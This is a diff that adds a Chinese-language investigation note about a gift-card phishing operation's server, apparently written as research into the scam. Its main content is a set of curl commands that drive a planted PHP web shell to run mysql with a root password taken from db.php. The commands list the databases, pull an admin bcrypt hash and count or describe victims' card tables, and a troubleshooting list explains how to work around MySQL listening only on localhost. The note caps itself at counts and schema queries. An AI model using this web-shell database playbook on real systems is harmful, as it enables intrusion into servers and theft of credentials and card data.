@@ -1,0 +1,37 @@
+## 追加：两库盘点口径（finding#568，与 finding#567 同一 session_id=2 会话实测）
+
+前置与步骤同本条第二节第 2、3 段（读 `php/db.php` 拿明文口令 → 借 popen 马代跑 `mysql` 客户端，因 MySQL 仅监听 127.0.0.1）。
+
+```bash
+C=$HOST/php/uploads/cards/front_$H.php?cmd=
+# 两库确认
+curl -sk -A "$UA" "${C}mysql -u <user>_root -p'<口令>' -e 'SHOW DATABASES;'"
+# → giftcar2_card, giftcar2_validator
+
+# 业务/后台库（<user>_validator）
+curl -sk -A "$UA" "${C}mysql -u <user>_root -p'<口令>' <user>_validator -e 'select id,email,password from admins;'"
+# → 1 行，test@example.com，$2y$12$...(bcrypt, cost 12)
+curl -sk -A "$UA" "${C}mysql -u <user>_root -p'<口令>' <user>_validator -e 'select count(*) from informations;'"
+# → 183（受害者提交的卡数据）
+curl -sk -A "$UA" "${C}mysql -u <user>_root -p'<口令>' <user>_validator -e 'select * from wallets;'"
+# → 4 条收款/归集地址
+
+# 真实礼卡资产库（<user>_card）—— 只做计数与结构统计，不导出明文
+curl -sk -A "$UA" "${C}mysql -u <user>_root -p'<口令>' <user>_card -e 'select count(*) cnt, count(distinct cardnum) uniq from giftcards;'"
+# → cnt=735, uniq=432
+curl -sk -A "$UA" "${C}mysql -u <user>_root -p'<口令>' <user>_card -e 'describe giftcards;'"
+# → 列含 cardnum/cardpin/cardCvc/cardExpM/cardname/datex 等
+curl -sk -A "$UA" "${C}mysql -u <user>_root -p'<口令>' <user>_card -e 'select cardname,count(*) from giftcards group by cardname order by 2 desc;'"
+# → Apple 401 / Amazon 104 / Sephora 93 / Xbox 68 / eBay 37 ...
+```
+
+### 判据
+`SHOW DATABASES` 同时出现 `<user>_validator` 与 `<user>_card`；两库均能用 db.php 里的同一 root 口令连上并 `count(*)` 出数 → 明文凭据真实可用，且凭据的授权范围覆盖「后台业务库 + 受害者卡资产库」两处。
+
+### 失败常见原因
+- MySQL 仅 `bind 127.0.0.1`：外部直连必然失败，必须借脚本驻留入口在马里跑 `mysql`/PHP mysqli。
+- 把错误日志里被 PHP 8.2 `SensitiveParameterValue` 掩码后的口令当真实口令：以源码 `db.php` 里的明文为准。
+- 表名/列名与预想不符（不叫 `cards` 而叫 `informations`；卡表在另一个库）：先 `SHOW TABLES`/`DESCRIBE` 再取数。
+
+### 红线
+本条库内数据是受害者真实礼卡资产（PAN/PIN/CVV）。**只做 count/describe 等结构统计**，不导出、不落盘任何卡号/PIN/PII 明文；不对外使用。
